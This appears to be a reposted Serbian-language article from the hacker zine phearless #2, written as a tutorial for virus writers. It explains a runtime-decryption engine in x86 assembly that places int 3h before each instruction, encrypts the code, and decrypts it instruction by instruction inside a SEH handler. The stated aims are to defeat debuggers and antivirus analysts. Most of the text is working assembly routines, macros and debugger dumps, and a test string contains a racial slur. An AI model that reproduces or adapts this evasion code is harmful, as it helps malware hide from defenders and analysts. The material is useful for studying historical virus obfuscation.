@@ -1,0 +1,1457 @@
+phearless — 2x02 Runtime Decryption and Meta Swap Engine
+
+2x02 Runtime Decryption and Meta Swap Engine
+eZine lover (@eZine)
+Published in 
+phearless
+ · 2 years ago
+
+ 
+                            ................... 
+                      ...::: phearless zine #2 :::... 
+		       
+.............>---[ Runtime Decryption and Meta Swap Engine ]---<............... 
+
+...........................>---[ by deroko ]---<...............................                     
+			                                      deroko[at]gmail[dot]com 
+			                                 http://deroko.headcoders.net 
+								 
+                            Runtime dekripcija  
+
+Runtime Dekripcija Teorija 
+        
+Ovo bi znacilo da je kod enkriptovan i da se tokom samog izvrsavanja dekriptuje. 
+Posto sam kratak sa vrmeneom, moram da napisem ono do cega sam ja dosao i ono sto 
+kod mene radi. Ovaj kod nisam opet zbog vremena bio u mogucnosti da uradim da se 
+prosto ubacuje u kod nekog virusa kao i moj Meta-swap-engine.  
+Naime runtime dekripcija se sastoji u tome da moramo nekako dekriptovati sledecu 
+instrukciju pre  nego sto EIP pokaze na nju. To se najbolje moze postici preko  
+int 3h koja ce signalizirati breakpoint. Zatim moramo postaviti nas SEH handle  
+koji ce da procesira ovaj exception. Dobra strana ovog koda je u tome sto ce  
+debuggeri da uhvate int 3h kao breakpoint i nas SEH nece biti ucitan. Dakle  
+anti-debug tehnika koja moze lepo da posluzi. Ne savrsena, ali lepo radi. 
+Nedovrsena tehnika ali ce lepo posluziti ako zelite da se bavite ovom tematikom. 
+        
+Problemi koje sam imao i sa kojima sam se susreo. 
+        
+Prvo i osnovno je da u glavi imate nacisto sta cete da radite jer u suprotnom  
+cete naleteti na gomilu problema koji mogu u pocetku da izgledaju bezazleno. Ja  
+licno kad sam ovo poceo da pisem nisam u glavi imao nacisto sta hocu, vec sam  
+samo znao da ocu int 3h da koristim, kako sta gde? Pojma nisam imao jer nisam  
+dugo mislio o tome. Dakle papir/olovka ideja, to je nekih 2-3 sata razmisljanja, 
+a tako cete sacuvati dosta vremena kod pisanaj koda i znacete sta treba da se  
+menja ili gde moze da ne pasuje. Pogotovo je jebeno ako ovaj kod tracujete kroz  
+neki debugger jer int 3 kao sto rekoh hvata debugger tako da necete moci da  
+pratite izvrsavanje svog koda. Ali o tome kako pratiti i sta ciniti cemo na kraju. 
+Drugi problem koji je malo, da kazem, ahhhmm jeben, jeste jmp/call/jcc koji se 
+moraju preurediti kako bi preskocili silne int 3 koje smo ubacili ispred svake  
+instrukcije. Engin trenutno moze da se izbori sa short relativnim call i short  
+jcc/jmp koji idu napred i unatraske :) Sto potvrdjuje kod koji sam dao za 
+testiranje. Naime svaku instrukciju moramo posmatrati kao jednu grupu. 
+Dakle ovako nesto : 
+       1.     mov    eax, ebx 
+       2.     push   eax 
+       3.     pop    ebx 
+       4.     call   __negde 
+       Svaka instrukcija i int3h ispred nje predtsavlja posebnu grupu: 
+       1.     int    3h 
+              mov    eax, ebx 
+       2.     int    3h   
+              push   eax 
+       3.     int    3h 
+              pop    ebx 
+       4.     int    3h 
+              call   __negde 
+        
+Dakle kao sto vidimo moramo razmisljati ko da imamo grupu instrukcija gde se  
+svaka sastoji od int 3h i nase instrukcije. Ukoliko zelite lakse ovo da kodirate, 
+mozete jednostavno napraviti makro koji ce sve umesto vas uraditi: 
+       fuck_kav_sophos      macro param 
+              int    3h 
+              param 
+       endm 
+        
+       i kodirate ovako nesto: 
+       fuck_kav_sophos      <mov   eax, ebx> 
+        
+Mada to resenje jeste elegantno, ali nije zanimljivo :) Jer Assembler ce sam  
+modifikovati sve call/jmp/jcc bilo kakvi da su dirketni, indirektni, kratki,  
+dugi :) A mi zelimo da rucno sve uradimo a zamislite kod virusa koji izgleda ovako : 
+       fuck_kav_sophos      <call  [ebp.pMessageBoxA]> 
+        
+i tako dalje i tako dalje, mada, normalno ime moze da bude krace, ali ja licno  
+mrzim KAV i Sophos i zato koristim ovakva imena za moje makroe, a ako se procitali  
+moj tekst o BlackHand.w32 onda me i razumete sto takve macro-e koristim. 
+No zavisnosti od toga, da li koristimo makroe ili pak koristimo generisanje  
+int 3h u nasem kodu nas pristup je drugaciji i daleko slozeniji. 
+
+Budimo ludi i ne koristimo makro: 
+        
+Ok ovaj deo je mnogo slozeniji nego sto na prvi pogled moze da izgleda. Algoritam  
+za to je sledeci. 
+       1. Nadjimo duzinu svih instrukcija i ubacimo ih u neki buffer 
+       2. Prelistajmo taj buffer i dodajemo int 3h ispred svake instrukcije int 3h 
+       3. Redirektujemo nekoliko jmp/call/jcc 
+       4. Kriptujemo sve instrukcije sa nekim lakim algoritmom 
+       5. Namestimo nas SEH koji ce on-da-fly da dekriptuje pojedinacno svaku  
+          instrukciju 
+        
+1. Trazenje duzine instrukcija nije lak posao ako odlucite to sami da radite i  
+da sami piste engin za to. Zato ja koristim uNdErX-ov MLDE32, a na raspolaganju  
+vam stoje jos 2 dobra engina, a to su z0mbie - LDE i roy 'g' biv - RGBLDE koji  
+su fenomenalni i koji ce takodje lepo odraditi posao za vas. A download za njih  
+mozete naci u delu reference(VX Heavens). 
+Kod koji ce to odraditi za nas je sledeci : 
+        
+       __find_len:          call   mlde32, ebx 
+                            stosd 
+                            add    ebx, eax 
+                            cmp    ebx, offset __end_dummy 
+                            jb     __find_len 
+        
+Pri cemo edi pokazuje na buffer koji cuva duzinu instrukcija, a ebx na deo koda  
+ciju duzinu instrukcija trazimo. Ovaj deo je prost kad imate gotov LDE (Length  
+Dissasembler Engin), ali ako zelite da piste svoj, zelim vam puno srece u 
+analiziranju tablica sa instrukcijama koje se mogu naci u intell developer IA32  
+Guide - Volume 2. Dakle jednom recju srecno, ako ste ludi da sami trazite duzinu 
+instrukcija.  
+        
+2. Ok posto sad znamo kolika je duzina svake instrukcije moramo ispred svake  
+dodati int 3h. Dakle moramo imati i poseban buffer u kome cemo konstruisati novi 
+kod. Algoritam je sledeci u buffer stavljamo int 3h, zatim kopiramo instrukciju, 
+onda opet int 3h pa opet kopiramo instrukciju i tako u krug. 
+Kod koji to radi za nas je sledeci: 
+                            mov    edx, instrlen        ;when intstrlen == 0 end of code 
+                            mov    esi, offset __dummy  ;offset of code 
+                            mov    edi, memptr          ;new buffer in edi 
+       __cycle_and_store:   mov    al, int3opcode 
+                            stosb 
+                            mov    ecx, dword ptr[edx] 
+                            rep    movsb 
+                            add    edx, 4 
+                            cmp    dword ptr[edx], null 
+                            jne    __cycle_and_store                       
+        
+Dakle krajnje prosto, edx ima buffer koji cuva duzinu instrukcija, esi pocetak  
+koda, a edi pokazuje na buffer u kojicemo kopirati instrukcije. I idemo: 
+       mov    al, int3opcode         ;gde je int3opcode = 0xCC 
+       stsob                         ;stavimo int3 ispred instrukcije 
+       mov    ecx, dword ptr[edx]    ;u ecx ide duzina instrukcije 
+       rep    movsb                  ;kopirajmo instrukciju u buffer 
+       add    edx, 4                 ;duzina sledece instrukcije 
+       cmp    dword ptr[edx], null   ;da li je duzina sledece instrukije 0? 
+       jne    __cycle_and_store      ;ne - idemo opet u petlju, da - zavrsili  
+                                     ;smo sa ovim delom 
+        
+3. Ovo je ubedljivo najtezi deo koda, ovde cu izloziti teoriju, a u kodu mozete 
+videti kako to radi, pa cete shvatiti sto je moj predlog koristi makroe prilikom 
+kodiranja ovakvog koga. Prvo moramo razmisliti sta to i kako cemo redirectovati? 
+Nas algoritam za reloakciju jmp/jcc/call zavisi od toga da li je u pitranju  
+jcc/jmp ili call, a za svaki od njih da li sakcemo napred ili unazad. 
+Prvo moramo znati duzinu ovih instrukcija unapred i znati koje da procesiramo  
+kroz nas algoritam cime umanjujemo vreme koje nam je potrebno za relokaciju i  
+kod ide brze. Takodje moramo znati tacno sta cemo procesirati kroz kod. jmp/jcc  
+2 byte, call relativni 5 byte. Dakle procesiramo instrukcije koje su duge 2 i 5  
+byte, a pritom proveravamo da li je u pitanju call ili jmp/jcc, a u okvirus svake  
+od njih moramo proveriti da li je u pitanju signed ili usnigned i onda ih po tom 
+principu redirektovati. Kod koji radi ovaj deo drugi deo posla je malo konfuzan 
+i ni meni nije licno jasno sta sam ja tu sve radio, ali imate kod pa mozete  
+pogledati. Ja cu se ovde kratko osvrnuti samo na algoritam koji procesira duzinu 
+instrukcija: 
+        
+                            mov    esi, memptr 
+                            inc    esi    ;skip int 3h 
+                            mov    edx, instrlen 
+       __cycle_lens:        cmp    dword ptr[edx], null 
+                            je     __@@3 
+                            cmp    dword ptr[edx], 2     ;is it jcc/jmp opcode len?                      
+                            je     __change_jccjmpcall 
+                            cmp    dword ptr[edx], 5     ;is it call maybe? 
+                            jne    _@3                    
+       ;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;; 
+       ; check for call/jmp/jcc 
+       ;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;; 
+       __change_jccjmpcall: 
+                            xor    eax, eax 
+                            xor    ebx, ebx 
+                            xor    ecx, ecx 
+                            lodsb 
+                            cmp    al, callopcode 
+                            je     __call 
+                            cmp    al, jmpopcode 
+                            je     __jmp_jcc 
+                            and    al, 11110000b 
+                            cmp    al, jccopcode 
+                            je     __jmp_jcc 
+                            dec    esi      
+                            jmp    _@3 
+                                                          
+Dakle to je algoritam za procesiranje shot jmp/jcc i relativnog near call s tim  
+sto je kod koji vrsi redirekciju jmp/call/jcc malko slozeniji. On u sustini radi  
+ovako: Uzimimo offset na koji pokazuje jmp/jcc/call (ubuduce jjc skraceno), zatim  
+uzmemo duzinu instrukcija i oduzimamo od offseta duzinu instrukcija pri cemu  
+moramo voditi racuna koliko instrukcija imzedju ima. Ja korsitim ecx kao counter  
+jer za svaku instrukciju moramo dodati 1 sto je jednako duzini int 3 + instrukcija.  
+Kad dodjemo do 0, uzmemo raniju vrednost i na nju dodamo/oduzmemo broj koji je  
+dobijen u counteru (ecx u ovom slucaju) i na taj nacin smo izvrsili uspesno  
+redirekciju jjc. Pri tom moramo voditi racuna da li je rec o jcc koji idu napred 
+ili unazad. Kod koji to proverava je sledeci (obratite paznju da jmp/jcc su  
+praceni sa 1byte offsetom dok je call pracen sa 4 byte): 
+        
+       jccsigned            equ    80h  
+       callsigned           equ    80000000h 
+        
+                            test   al, jccsigned    ; napred ili nazad 
+                            jnz     __jcc_backward  ; <- jcc/jmp ide unazad 
+                      
+                            test   eax, callsigned  ; napred ili nazad? 
+                            jnz    __call_backward  ; <- call ide unazad 
+                             
+U zavisnosti od napred/nazad nas algoritam je razlicit ali za to vam prepustam  
+kod, jer sam se i ja namucio da sve to odradim :) 
+        
+4. Posto smo sve ovo zavrsili, red je da kriptujemo instrukcije nekim laganim  
+algoritmom, ja sam se odlucio za ror al, 4 ili rol al, 4 jel su oba ista kad se  
+koriste sa brojem koji predtavlja sredinu registra: 
+       ror eax, 16 = rol eax, 16 
+       ror ax, 8   = rol ax, 8 
+       rol al, 4   = rol al, 4 
+No nebitno, ono sto je kljucno sto sam se opredelio za ovaj algoritam jeste sto  
+mogu mirne duse da na taj nacin kriptujem ceo buffer bez brige da ce se int 3h sjebati.  
+int 3h opcode = 0xCC kad ga rolujemo za 4 on je opet 0xCC pa mi taj algoritam  
+dodje nekako lepsi. Normalno da mozete da kriptujete na druge nacine ali morate  
+voditi racuna o tome da int 3h ostane netaknut u tom slucaju. Kod koji radi ovu 
+prostu enkripciju je sledeci: 
+        
+                            mov    edx, instrlen 
+                            xor    ecx, ecx 
+                            xor    ebx, ebx 
+                            xor    eax, eax 
+       __len_of_memptr:     inc    ecx 
+                            add    ecx, dword ptr[edx] 
+                            add    edx, 4 
+                            cmp    dword ptr[edx], null 
+                            jne    __len_of_memptr 
+                            mov    esi, memptr 
+                            mov    edi, esi 
+       __crypt_memptr:      lodsb 
+                            ror    al, 4 
+                            stosb 
+                            loop   __crypt_memptr 
+Algoritam je prost, izracunamo duzinu svih instrukcija i za svaku instrukciju  
+inkremenujemo ecx koji ce nam na kraju reci koliko je duzina buffera + int 3h  
+ispred svake instrukcije. Posle toga idemo prost loop sa lodsb/stosb i enkripcijom  
+izmedju ( ror al, 4) To je to buffer je enkriptovan, a evo i kako zigleda sa i  
+bez enkripcije: 
+        
+       00830000   CC               INT3 
+       00830001   B8 3CCCB81D      MOV EAX,1DB8CC3C 
+       00830006   CC               INT3 
+       00830007   8EE7             MOV FS,DI                                ; Modification of segment register 
+       00830009   0000             ADD BYTE PTR DS:[EAX],AL 
+       0083000B   00CC             ADD AH,CL 
+       0083000D   AB               STOS DWORD PTR ES:[EDI] 
+       0083000E   FFFF             ???                                      ; Unknown command 
+       00830010   FFFF             ???                                      ; Unknown command 
+       00830012   CC               INT3 
+       00830013   BE E6CC05CC      MOV ESI,CC05CCE6 
+       00830018   B8 444240CC      MOV EAX,CC404244 
+       0083001D   384C40 CC        CMP BYTE PTR DS:[EAX+EAX*2-34],CL 
+       00830021   33BD CC18BE19    XOR EDI,DWORD PTR SS:[EBP+19BE18CC] 
+       00830027   FF68 78          JMP FAR FWORD PTR DS:[EAX+78]            ; Far jump 
+       0083002A   CC               INT3 
+       0083002B   35 CC183F70      XOR EAX,703F18CC 
+       00830030   56               PUSH ESI 
+       00830031   51               PUSH ECX 
+       00830032   41               INC ECX 
+       00830033   CC               INT3 
+       00830034   35 CCB8CFCC      XOR EAX,CCCFB8CC 
+       00830039   33BD CC18BE00    XOR EDI,DWORD PTR SS:[EBP+BE18CC] 
+       ... 
+        
+       I bez enkripcije kako to izgleda: 
+        
+       00830000   CC               INT3 
+       00830001   8BC3             MOV EAX,EBX 
+       00830003   CC               INT3 
+       00830004   8BD1             MOV EDX,ECX 
+       00830006   CC               INT3 
+       00830007   E8 7E000000      CALL 0083008A 
+       0083000C   CC               INT3 
+       0083000D   BA FFFFFFFF      MOV EDX,-1 
+       00830012   CC               INT3 
+       00830013   EB 6E            JMP SHORT 00830083 
+       00830015   CC               INT3 
+       00830016   50               PUSH EAX 
+       00830017   CC               INT3 
+       00830018   8B4424 04        MOV EAX,DWORD PTR SS:[ESP+4] 
+       0083001C   CC               INT3 
+       0083001D   83C4 04          ADD ESP,4 
+       00830020   CC               INT3 
+       00830021   33DB             XOR EBX, EBX 
+       ... 
+
+       Dakle potpuno isti kod samo kriptovan, i potpuno mu je promenjen smisao. 
+        
+5. Najvazniji deo ovog koda je u SEHu. Naime int 3h generise izuzetak (exception) 
+koji debuggeri hvataju i on nije nista drugo do breakpoint, no medjutim mi moramo 
+da napravimo nas SEH koji ce uhvatit int 3h, za zatim dekriptovati instrukciju  
+iza njega i prenete izvrsavanje koda na tu instrukciju do sledeceg int 3h, krajnje  
+lepo i jasno. Priliko setovanja SEHa, ovo valjda znate, nama je najvazniji treci  
+parametar koji ta struktura prima, a to je pointer na CONTEXT od programa ciji  
+je exception uhvacen. CONTEXT je struktura koja sadrzi sve registre koje program 
+koristi, ali je nama najbitniji EIP jer buduci da EIP pokazuje na int3 iza koje  
+sledi instrukcija, znamo gde treba da vrsimo dekripciju i dokle da je vrsimo  
+(do sledeceg int 3h). Lepota ovog koda je u tome sto ce debugger, biti nemocan  
+pred ovim kodom buduci da ce on hvatati int 3h kao breakpoint. Dakle nesumnjivo  
+ANTI-DEBUG tehnika. No kako taj SEH izgleda u praksi: 
+        
+       sehhandle     proc C pException:DWORD, pFrame:DWORD, pContext:DWORD, param:DWORD 
+                            mov    ebx, pContext 
+                            mov    esi, [ebx.CONTEXT_Eip]     
+                                                             
+                            inc    esi 
+                            mov    edi, esi 
+       __decrypt:           lodsb 
+                            ror    al, 4 
+                            stosb 
+                            cmp    al, int3opcode 
+                            jne    __decrypt 
+                            mov    ebx, pContext 
+                            inc    [ebx.CONTEXT_Eip]       
+                            xor    eax, eax 
+                            ret     
+       sehhandle     endp        
+        
+Dakle ebx pokazuje na CONTEXT i u esi stavljamo EIP odnosno mesto gde se pojavio  
+exception, takodje moj savet je da proveravamo da li je rec o int 3h exceptionu  
+preko pException jer cemo tako lako moci da znamo da li je to exception koji ovaj  
+SEH treba da procesira ili pak neki drugi u nizu koji budemo postavili(program  
+moze da ima vise SEH recimo po jedan za svaku gresku) 
+Idemo dalje : 
+              inc    esi  
+              pokazuje na kriptovanu instrukciju koja ide odma iza int 3h 
+              i onda idemo ista dekripcija ko i enkripcija 
+              lodsb 
+              ror    al, 4 
+              stosb 
+i tako u krug dok ne naidjemo na sledeci int3opcode 
+Posle toga uvecavamo EIP za 1 kako bi program nastavio izvrsavanje sa dekriptovane i 
+instrukcije setujemo eax na 0 kako bi nastavili izvrsavanje sa mesta na koje  
+pokazuje EIP i voila sve u krug dok nas kod ne zavrsi sa izvrsavanjem samog sebe. 
+        
+       U test programu koji sam prilozio mozzete videti kako to radi u praski. 
+
+Budimo pametni i koristimo MAKROe: 
+        
+Na ovaj nacin izbegavamo sve probleme sa kojima smo se susretali malopre, lepo  
+Mental Driler kaze RAZMISLJAJTE MAKROIMA. Ovo resenje je tako lako i elegantno 
+da ja nemam reci. Ako ste ludi i mazohista koristicete gornje resenje, medjutim  
+ako ste pametni kao sto ja nisam bio onda cete odma udariti na makroe i resicete 
+sve svoje muke. Ono sto vam nisam rekao na pocetku, a bitno je da se kod mora  
+zavrsiti sa int 3h na kraju kako bi nas SEH znao dokle da dekriptuje postojecu  
+instrukciju. 
+        
+       Dakle evo su dva makroa koje ja koristim u te svrhe: 
+        
+       fuck_kav_sophos      macro param 
+                     int    3h 
+                     param 
+       endm   
+        
+       end_fuck_kav_sophos_code    macro 
+                     int    3h 
+       endm   
+        
+       I kod koji te makroe koristi: 
+        
+        
+       __fuck_kav_sophos:   fuck_kav_sophos <push       0> 
+                            fuck_kav_sophos <push       offset mTitle> 
+                            fuck_kav_sophos <push       offset mText> 
+                            fuck_kav_sophos <push       0> 
+                            fuck_kav_sophos <call       MessageBoxA> 
+                            fuck_kav_sophos <call       __dummy> 
+                            fuck_kav_sophos <push       0> 
+                            fuck_kav_sophos <call       ExitProcess> 
+       __dummy:             fuck_kav_sophos <push       eax> 
+                            fuck_kav_sophos <jmp        __dummy2> 
+       __dummy3:            fuck_kav_sophos <pop        eax> 
+                            fuck_kav_sophos <ret> 
+       __dummy2:            fuck_kav_sophos <mov        eax, 0deadc0deh> 
+                            fuck_kav_sophos <jmp        __dummy3> 
+                            end_fuck_kav_sophos_code 
+       __end_fuck_kav_sophos: 
+        
+I kao sto vidite malo je komplikovano pisati ga, ali ako makro ima krace ime onda 
+ne vidim nikakav problem tu. Recimo fks makro bi mogao da se zove, skraceno od 
+fuck_kuv_sophos.(ovo dummy, dummy2 i dummy3 su tu cisto zbog testiranja koda) 
+        
+Seh je isti kao i gore, call/jmp/jcc su automatski sredjeni od strane kompajlera  
+i nama ostaje samo da se smejemo glupacima iz KAV i Sophosa dok analiziraju 
+ovakav kod. Da ne bude zabune, evo kako kod izgleda pre i posle enkripcije: 
+
+       00401024  |. CC             INT3 
+       00401025  |. 6A 00          PUSH 0                                   ; /Style = MB_OK|MB_APPLMODAL 
+       00401027  |. CC             INT3                                     ; | 
+       00401028  |. 68 00204000    PUSH makro.00402000                      ; |Title = "hello" 
+       0040102D  |. CC             INT3                                     ; | 
+       0040102E  |. 68 06204000    PUSH makro.00402006                      ; |Text = "Yo mY nIgGaZ" 
+       00401033  |. CC             INT3                                     ; | 
+       00401034  |. 6A 00          PUSH 0                                   ; |hOwner = NULL 
+       00401036  |. CC             INT3                                     ; | 
+       00401037  |. E8 4E000000    CALL <JMP.&USER32.MessageBoxA>           ; \MessageBoxA 
+       0040103C  |. CC             INT3 
+       0040103D  |. E8 09000000    CALL makro.0040104B 
+       00401042  |. CC             INT3 
+       00401043  |. 6A 00          PUSH 0                                   ; /ExitCode = 0 
+       00401045  |. CC             INT3                                     ; | 
+       00401046  \. E8 39000000    CALL <JMP.&KERNEL32.ExitProcess>         ; \ExitProcess 
+       0040104B  /$ CC             INT3 
+       0040104C  |. 50             PUSH EAX 
+       0040104D  |. CC             INT3 
+       0040104E  |. EB 04          JMP SHORT makro.00401054 
+       00401050  |> CC             INT3 
+       00401051  |. 58             POP EAX 
+       00401052  |. CC             INT3 
+       00401053  |. C3             RETN 
+       00401054  |> CC             INT3 
+       00401055  |. B8 DEC0ADDE    MOV EAX,DEADC0DE 
+       0040105A  |. CC             INT3 
+       0040105B  \.^EB F3          JMP SHORT makro.00401050 
+       0040105D     CC             INT3 
+
+       I posle nase drage enkripcije to izgleda ovako : 
+        
+       00401024  |. CC             INT3 
+       00401025  |. A6             CMPS BYTE PTR DS:[ESI],BYTE PTR ES:[EDI] ; /Style 
+       00401026  |? 00CC           ADD AH,CL 
+       00401028  |. 8600           XCHG BYTE PTR DS:[EAX],AL                ; |Title 
+       0040102A  |? 020400         ADD AL,BYTE PTR DS:[EAX+EAX] 
+       0040102D  |. CC             INT3                                     ; | 
+       0040102E  |. 8660 02        XCHG BYTE PTR DS:[EAX+2],AH              ; |Text 
+       00401031  |? 04 00          ADD AL,0 
+       00401033  |. CC             INT3                                     ; | 
+       00401034  |. A6             CMPS BYTE PTR DS:[ESI],BYTE PTR ES:[EDI] ; |hOwner 
+       00401035  |? 00CC           ADD AH,CL 
+       00401037  |. 8EE4           MOV FS,SP                                ; \MessageBoxA 
+       00401039  |? 0000           ADD BYTE PTR DS:[EAX],AL 
+       0040103B  |? 00CC           ADD AH,CL 
+       0040103D  |. 8E90 000000CC  MOV SS,WORD PTR DS:[EAX+CC000000]        ;  Modification of segment register 
+       00401043  |. A6             CMPS BYTE PTR DS:[ESI],BYTE PTR ES:[EDI] ; /ExitCode 
+       00401044  |? 00CC           ADD AH,CL 
+       00401046  \. 8E93 000000CC  MOV SS,WORD PTR DS:[EBX+CC000000]        ; \ExitProcess 
+       0040104C  |. 05 CCBE40CC    ADD EAX,CC40BECC 
+       00401051  |. 85CC           TEST ESP,ECX 
+       00401053  |. 3C CC          CMP AL,0CC 
+       00401055  |. 8BED           MOV EBP,EBP 
+       00401057  |? 0C DA          OR AL,0DA 
+       00401059  |? ED             IN EAX,DX                                ;  I/O command 
+       0040105A  |. CC             INT3 
+       0040105B  \. BE 3FCCC800    MOV ESI,0C8CC3F 
+        
+Carobno, magicno, predivno, zamislite nekoga ko gleda ovaj kod!? Jos sto je  
+najgore debugger hvata int 3h, ali ga ne prebacuje nasem SEHu i tako kod ostaje  
+ne dekriptovan. Jedino moze neki mazohista da ide rucno pa da dekriptuje  
+instrukciju po instrukciju, ali to je sizifov posao. Takodje moze i da se ubaci  
+slozenija enkripcija pojedinih instrukcija, ali je mana sto int 3h ne sme da bude  
+kriptovan. Razlog tome je kad imamo jmp/jcc/call, jer ako kriptujemo int3h na  
+mestima gde jjc skace mozemo otici na nepredvidivo mesto jer kriptovani int 3h  
+nece biti pravilno procitan od stane CPU i dobicemo gresku koju necemo znati da  
+lepo preradimo :) No i za to ima resenja. 
+        
+Ok posto zelimo da nas kod bude stealth sto vise, i da sakrijemo gomilu ovih 0xCC  
+(int 3h) mozemo pribeci nekim trikovima. Nas probelm predstavljaju, kao sto sam  
+malopre napomenuo jmp/jcc/call prilikom skakanja na kriptovan int 3h. U nacelu 
+mozemo da imamo dva resenja: 
+1. Da pratimo call/jmp/jcc i da na tim mestima ostavimo int 3h vidljiv (ovo je  
+   teze resenje) 
+2. Da postavimo markere koji bi nasem kripteru rekli koji int3h da ne dira. 
+        
+Prvo resenje odbacujem, jer nije elegantno i puno kodiranja treba. 
+Drugo resenje je mnogo bolje i lakse, jer lako mozemo naci set instrukcija koje  
+se veoma retko koriste i samim tim mozemo proveravati da li je o njima rec. U te 
+svrhe ja koristim sledeci makro: 
+        
+       fuck_kav_sophos_call_block  macro 
+                     pushf 
+                     popf 
+       endm 
+        
+Dakle tokom enkripcije samo trebamo proveriti da li je rec o ove dve instrukcije  
+i sam tim cemo znati da li int 3h treba ili ne treba dirati. Kod koji ce to  
+odraditi je sledeci: 
+        
+                            mov    ecx, __end_fuck_kav_sophos - __fuck_kav_sophos - 1 
+                            mov    esi, offset   __fuck_kav_sophos 
+                            inc    esi 
+       __cycle_crypt:       cmp    word ptr[esi], magic 
+                            jne    __cont_crypt 
+                            add    esi, 3               ;skip int3 after magic code 
+                            sub    ecx, 2 
+                            jmp    __looping 
+       __cont_crypt:        xor    byte ptr[esi], 0DEh 
+                            inc    esi 
+       __looping:           loop   __cycle_crypt 
+        
+Na ovaj nacin cemo omoguciti da se ne kriptuje int 3h posle pushf/popf kombinacije. 
+Medjutim ovde ima i par trikova na koje moramo paziti. Moj algoritam dekriptuje  
+instrukcije tako sto dekriptuje trenutni instrukciju i int 3h iza nje. Medjutim,  
+problem nastaje ako mi imamo ovakvu situaciju: 
+
+                            fuck_kav_sophos <call       __dummy> 
+       __dummy:             fuck_kav_sophos_call_block 
+                            fuck_kav_sophos <mov        eax, eax> 
+        
+       Ako to prebacimo u asm, imamo sledecu situaciju: 
+       1.                     int    3h 
+       2.                     call   __dummy 
+       3.__dummy:             pushf 
+       4.                     popf 
+       5.                     int    3h 
+       6.                     mov    eax, eax 
+        
+Kad moj SEH shvati da je u pitanju int 3h ispred call __dummy on ce dekriptovati 
+instrukcije dok ne nadje int 3h. U ovom slucaju on ce poceti od linije 2. i  
+zavristi na liniji 5. gde ce dekodirati int 3h u ispravnu instrukciju, ali ce u 
+na tom putu unistiti pushf/popf kombinaciju i kad SEH prebaci kontrolu na call  
+__dummy mi cemo uleteti na unistene pushf/popf i nas program ce pasti. Trik ka  
+zaobilazenju ovog je opet koriscenje int 3h. Dakle gornji kod prepisan bi trebalo 
+ovako da izgleda: 
+       1.                     int    3h 
+       2.                     call   __dummy 
+       3.                     int    3h 
+       4.__dummy:             pushf 
+       5.                     popf 
+       6.                     int    3h 
+       7.                     mov    eax, eax        
+        
+ovako ce SEH znati da dekriptuje call do sledeceg int 3h, trik nije u tome da se 
+int 3h stavi iza call, vec ispred fuck_kav_sophos_call_block makroa. Ja u te  
+svrhe koristim makro marker i on je kranje prost: 
+        
+       marker                      macro 
+                            int    3h 
+       endm 
+        
+       Kod bi trebalo ovako da izgleda kako bi uspesno radio: 
+        
+                            fuck_kav_sophos <call       __dummy> 
+        
+                            marker                      ;<--------evo ga marker!!!! 
+       __dummy:             fuck_kav_sophos_call_block 
+                            fuck_kav_sophos <mov        eax, eax>        
+        
+Medjutim, ajmo dalje i recimo da hocemo da ubacimo neki kod ili eventualno neki  
+SEH koji je pisao Jacky Qwerty. Recimo kad proveravamo da li je EXE validan PE, 
+moze se desiti (veoma retko ali moze) da je offset koji pokazuje na PE negativan 
+broj i da cemo njegovim dodavanjem na base adresu mapiranog fajla skociti bog te 
+pita gde, sto ce prouzrokovati Exception. No jacky qwerty je u svojim fenomenalnim  
+include fajlovima, koji su za pisanje virusa "must have" napravio odlicna dva makroa 
+za procesiranje gresaka. No problem sa njima je sto svaku gresku hvataju i skacu 
+tamo gde smo mi odredili. Ukoliko ovakav SEH postavimo pre naseg dekriptor SEH, 
+nas SEH nece ni moci da dekriptuje instrukcije. U te svrhe ja izbegavam da  
+koristim fuck_kav_sophos makro, dok se nalazimo u okviru koda koji moze da pukne  
+(ali i ne mora). Problem je ovde opet isti kao i call/jmp/jcc jer gore instrukcije  
+nece reci nasem SEH gde je kraj. Doduse ovo nije problem jer cemo dekriptovati  
+instrukciju iz fuck_kav_sophos makroa, ali i gole instrukcije do sledeceg makroa.  
+Rezmotrimo sledeci kod: 
+       1.                     fuck_kav_sophos <call       MessageBoxA> 
+       2.                     @SEH_SetupFrame <jmp __safe> 
+       3.                     xor    eax, eax 
+       4.                     mov    dword ptr[eax], eax 
+       5.__safe:              @SEH_RemoveFrame        
+       6.                     fuck_kav_sophos <call       __dummy> 
+        
+Nas SEH ce dekriptovati od linije 1 do linije 5 (i liniju 5 ujedno), medjutim ja 
+hocu da se dekriptuje instrukcija po instrukcija. Dakle resenje je pre golog koda  
+ubaciti opet int 3. Ja za to opet koristim makro (iako moze rucno, ali mi je  
+lakse da analiziram kod) 
+        
+       fuck_kav_sophos_code_block  macro 
+                            int    3h 
+       endm                      
+        
+Znaci opet dajemo znak nasem SEH dekriptoru gde da se zaustavi. I da ne dekriptuje 
+vise nego sto bi trebalo da dekriptuje. Da iskren budem, ovaj deo je sasvim 
+opcionalan i nije ga neophodno koristiti uopste. Ali eto ja sam se zainatio da  
+se sve dekriptuje svojim redom i tako neka i bude. 
+Sve u svemu prepravljen kod bi izgledao nesto ovako: 
+        
+                            fuck_kav_sophos <call       MessageBoxA> 
+                      
+                            fuck_kav_sophos_code_block 
+                            @SEH_SetupFrame <jmp __safe> 
+                            xor    eax, eax 
+                            mov    dword ptr[eax], eax 
+       __safe:              @SEH_RemoveFrame 
+                     
+                            fuck_kav_sophos <call       __dummy> 
+I sad ce SEH da dekriptuje <call   MessageBoxA>, i onda ce posebno dekriptovati  
+nase instrukcije. Opet da napomenem, ovo je opcionalno i nije neophodno. Takodje 
+se podrazumeva da posle svog code block-a imate i fuck_kav_sophos makro kako bi  
+SEH znao dokle da dekriptuje. 
+Sad da vidimo kako taj kod izgleda u ASM kroz novu enkripciju/dekripciju: 
+        
+       00401033   . CC             INT3 
+       00401034   . 6A 00          PUSH 0                                   ; /Style = MB_OK|MB_APPLMODAL 
+       00401036   . CC             INT3                                     ; | 
+       00401037   . 68 00204000    PUSH makro2.00402000                     ; |Title = "hello" 
+       0040103C   . CC             INT3                                     ; | 
+       0040103D   . 68 06204000    PUSH makro2.00402006                     ; |Text = "Yo mY nIgGaZ" 
+       00401042   . CC             INT3                                     ; | 
+       00401043   . 6A 00          PUSH 0                                   ; |hOwner = NULL 
+       00401045   . CC             INT3                                     ; | 
+       00401046   . E8 82000000    CALL <JMP.&USER32.MessageBoxA>           ; \MessageBoxA 
+       0040104B   . CC             INT3 
+       0040104C   . E8 06000000    CALL makro2.00401057 
